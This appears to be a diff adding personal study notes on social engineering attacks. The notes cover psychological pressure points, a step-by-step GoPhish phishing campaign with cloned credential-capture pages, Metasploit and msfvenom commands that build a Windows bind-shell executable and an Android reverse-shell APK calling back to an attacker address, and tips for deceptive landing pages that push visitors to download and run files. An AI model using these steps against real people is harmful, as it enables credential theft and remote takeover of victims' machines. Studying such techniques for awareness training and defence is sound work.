@@ -1,0 +1,55 @@
+There are four key areas of focus:
+1. Five Opportunities In Human Psychology
+   - Greed influences emotions as well as logic. People want to possess things that they don’t need.
+   - Fear can occur when people worry about the future or when people start focusing on regrets. fear of missingout
+   - Urgency makes people panic and take action.
+   - Curiosity is the continual desire to discover and investigate new things.
+   - Helpfulness is an opportunity that enables teamwork and supporting one another for a greater good or larger purpose.
+   
+
+2. Phishing Simulations
+   - we are targeting to people not technology as people may be engineered easily
+   tools like "GoPhish" can be used to simulate email phising attack
+    - configure sending profile
+	- users and group, create user group and add user (email one by one)
+	- users and group, create user group and add user (email one by one)
+	- landing page after cling link were user go to...(import an exixting website to create clone of the page, also has option for password, the configure redirect link so that user doesn't know anything)
+	- email template,subject and body use {{.URL}} so that the landing page will be used
+	- campaing start, choose email template, landing page, sending profile, user group, finally launch campaign to start
+	- Dashboard will be opened and show teh summary.
+	
+3. Creating Malware
+   - Payload: the malicious code responsible for exploiting the target’s device. When a user opens a file, payload code is executed, infecting the. machine
+   - Handler: a command and control center that issues the commands for the payload to execute on the target machine.
+   
+   Establishing a Connection Between the Target and Attacker there are two 
+   1. Bind connection
+      - The payload starts a listener on the target’s machine which opens a port.
+      - The attacker connects to the newly opened port and issues commands using the handler.
+      - Bind connections are useful when the firewall allows inbound connections.
+   2. Reverse connection
+      - The exploit code initiates a connection back to the attacker’s machine
+      - A listener on the attacker's machine is running and waiting for any connection that comes in.
+      - Reverse connections are useful when the firewall allows outbound connections.
+   Creating Malware Using Metasploit-Framework
+    1. msfconsole                 # Open a terminal window and launch the Metasploit framework
+	2. use exploit/multi/handler  # Load the Handler module
+	3. show payloads              # see the list of available payloads
+	4. set payload windows/shell_bind_tcp # Set the desired payload
+	5. show options               # check the options
+	6. set lport 123			  # set options in bind connection this lport referes to the target port
+	7. msfvenom -p windows/shell_bind_tcp lport=123 -f exe > ~/Desktop/evil.exe  # create payload - msfvenom -p (payloadhere) (optionshere) -f (formathere)
+	  msfvenom -p android/shell/reverse_tcp LPORT=22 LHOST=10.10.10.7 -f raw > ~/Desktop/payload2.apk # for android
+	8. msfvenom --list formats.   # check available format
+	once the payload executed in target no run the handler here in attack machin to connect to the target
+	9. run                        # run the handler for connection
+	
+4. Landing Page For SE (Social Engineering)/Creating Websites For Social Engineering Attacks
+    - Bold Heading - Should never go more than 7-8 words, grab attention, and is clear.
+    - Sub Heading - Talk about results or the benefit.
+    - Video - Show yourself and create trust.
+    - Images - Convey your main idea clearly and reinforces the same idea three times with slight changes.
+    - Text - Keep it short, give them 5 to 6 reasons, and increase their confidence.
+    - Social Proof - Help them overcome their fears by showing what other people feel or have felt.
+    - Call to Action - ask them to take some action like create an account, download and run something, or simply call you.
+	- use https://www.fakenamegenerator.com/ https://generated.photos/ for images
